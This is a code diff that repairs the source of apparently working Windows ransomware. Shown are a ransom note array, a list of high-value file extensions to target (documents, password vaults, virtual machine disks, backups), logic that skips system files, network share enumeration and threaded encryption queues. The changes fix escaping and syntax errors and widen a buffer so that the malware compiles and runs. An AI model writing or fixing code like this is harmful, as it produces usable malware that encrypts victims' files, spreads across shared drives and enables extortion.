@@ -108,7 +108,8 @@ static const CHAR ransom_note[] =
 "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"
 ;
 
-static QUEUE que_f;`nstatic QUEUE que_h;
+static QUEUE que_f;
+static QUEUE que_h;
 static QUEUE que_p;
 static BOOL debug_mode = 0;
 
@@ -127,11 +128,11 @@ static HCRYPTPROV hProv = 0;
 #define CONST_CHUNK 0x400000
 #define CONST_BLOCKS 3
 
-static const WCHAR* high_value[] = { L.doc, L.docx, L.xls, L.xlsx, L.ppt, L.pptx, L.pdf, L.odt, L.rtf, L.txt, L.csv, L.sql, L.mdb, L.accdb, L.pst, L.ost, L.eml, L.msg, L.kdbx, L.key, L.pfx, L.psd, L.ai, L.indd, L.dwg, L.dxf, L.jpg, L.jpeg, L.png, L.tif, L.raw, L.cr2, L.nef, L.mp4, L.mov, L.zip, L.rar, L.7z, L.bak, L.vhdx, L.vmdk, L.qcow2, L.iso };
+static const WCHAR* high_value[] = { L".doc", L".docx", L".xls", L".xlsx", L".ppt", L".pptx", L".pdf", L".odt", L".rtf", L".txt", L".csv", L".sql", L".mdb", L".accdb", L".pst", L".ost", L".eml", L".msg", L".kdbx", L".key", L".pfx", L".psd", L".ai", L".indd", L".dwg", L".dxf", L".jpg", L".jpeg", L".png", L".tif", L".raw", L".cr2", L".nef", L".mp4", L".mov", L".zip", L".rar", L".7z", L".bak", L".vhdx", L".vmdk", L".qcow2", L".iso" };
 
 static BOOL is_high_value(LPCWSTR name) {
     for (int i = lstrlenW(name) - 1; i >= 0; i--) {
-        if (name[i] == L.) {
+        if (name[i] == L'.') {
             for (DWORD h = 0; h < _countof(high_value); h++) if (!lstrcmpiW(name + i, high_value[h])) return TRUE;
             return FALSE;
         }
@@ -378,7 +379,11 @@ void find_files_recursive(LPCWSTR dirPath)
                             if (
                                 lstrcmpiW(fd.cFileName + i, L".exe") == 0
                                 ||
-                                lstrcmpiW(fd.cFileName + i, L".dll") == 0`r`n                                ||`r`n                                lstrcmpiW(fd.cFileName + i, L".sys") == 0`r`n                                ||`r`n                                lstrcmpiW(fd.cFileName + i, L".mui") == 0
+                                lstrcmpiW(fd.cFileName + i, L".dll") == 0
+                                ||
+                                lstrcmpiW(fd.cFileName + i, L".sys") == 0
+                                ||
+                                lstrcmpiW(fd.cFileName + i, L".mui") == 0
                                 ||
                                 lstrcmpiW(fd.cFileName + i, RANSOM_EXT) == 0
                                 ) {
@@ -530,7 +535,7 @@ void find_files_network(LPNETRESOURCEW netRes)
 void enum_shares(LPCWSTR addr) {
     PSHARE_INFO_1 BufPtr, p;
     DWORD er = 0, tr = 0, resume = 0, i, res;
-    WCHAR unc[100];
+    WCHAR unc[300];
 
     do
     {
@@ -613,7 +618,8 @@ void entry() {
         DWORD dwNumberOfThreads = dwNumberOfProcessors * 4;
         DWORD dwNumberOfThreadsDivideBy2 = dwNumberOfThreads / 2;
 
-        _que_initialize(&que_f, dwNumberOfThreads * 6);`r`n        _que_initialize(&que_h, dwNumberOfThreads * 6);
+        _que_initialize(&que_f, dwNumberOfThreads * 6);
+        _que_initialize(&que_h, dwNumberOfThreads * 6);
         _que_initialize(&que_p, dwNumberOfThreadsDivideBy2 * 3);
 
         HANDLE* hP_Threads = (HANDLE*)_halloc(dwNumberOfThreadsDivideBy2 * sizeof(HANDLE));
